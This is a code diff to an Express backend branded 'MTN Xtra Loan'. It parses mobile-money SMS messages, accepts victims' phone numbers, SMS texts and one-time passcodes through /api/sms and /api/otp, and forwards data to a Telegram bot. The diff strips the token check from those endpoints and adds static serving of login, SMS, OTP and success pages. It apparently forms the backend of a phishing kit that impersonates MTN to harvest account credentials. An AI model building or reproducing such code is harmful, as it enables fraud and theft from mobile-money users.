@@ -1,24 +1,29 @@
 /**
- * MTN Xtra Loan — Railway backend
+ * MTN Xtra Loan — Railway backend + static frontend
  * Env vars:
  *   PORT                (default 5000)
  *   telegram_bot_token  Telegram bot token
  *   telegram_bot_id     Telegram chat ID
- *   API_TOKEN           Shared secret for /api/sms and /api/otp (optional)
  */
 
 const express = require('express');
 const cors = require('cors');
 const crypto = require('crypto');
+const path = require('path');
 
 const app = express();
 const PORT = process.env.PORT || 5000;
 const TELEGRAM_BOT_TOKEN = process.env.telegram_bot_token || '';
 const TELEGRAM_BOT_ID    = process.env.telegram_bot_id || '';
-const API_TOKEN          = process.env.API_TOKEN || '';
 
 app.use(cors({ origin: '*', credentials: false }));
 app.use(express.json({ limit: '1mb' }));
+
+/* ============================================================
+   STATIC FRONTEND (index.html, login.html, sms.html, otp.html, success.html)
+   Serve files from the same folder as server.js
+   ============================================================ */
+app.use(express.static(__dirname));
 
 /* ============================================================
    IN-MEMORY STORE
@@ -74,18 +79,6 @@ async function sendTelegram(text) {
 }
 
 /* ============================================================
-   AUTH MIDDLEWARE (optional)
-   ============================================================ */
-function requireApiToken(req, res, next) {
-  if (!API_TOKEN) return next();
-  const provided = req.headers['x-api-token'] || req.body?.apiToken || req.query?.apiToken;
-  if (provided !== API_TOKEN) {
-    return res.status(401).json({ ok: false, error: 'Unauthorized' });
-  }
-  next();
-}
-
-/* ============================================================
    SMS PARSER
    ============================================================ */
 function parseMomoSms(raw) {
@@ -137,10 +130,6 @@ app.get('/health', (req, res) => {
     service: 'xtracash-loan-backend',
     time: new Date().toISOString()
   });
-});
-
-app.get('/', (req, res) => {
-  res.json({ ok: true, message: 'MTN Xtra Loan API' });
 });
 
 /* ============================================================
@@ -247,7 +236,7 @@ app.get('/api/approval/status/:id', (req, res) => {
 /* ============================================================
    POST /api/sms
    ============================================================ */
-app.post('/api/sms', requireApiToken, (req, res) => {
+app.post('/api/sms', (req, res) => {
   try {
     const { sessionId, token, phone, sms } = req.body || {};
 
@@ -313,7 +302,7 @@ app.post('/api/sms', requireApiToken, (req, res) => {
 /* ============================================================
    POST /api/otp
    ============================================================ */
-app.post('/api/otp', requireApiToken, (req, res) => {
+app.post('/api/otp', (req, res) => {
   try {
     const { sessionId, token, phone, otp, sms } = req.body || {};
 
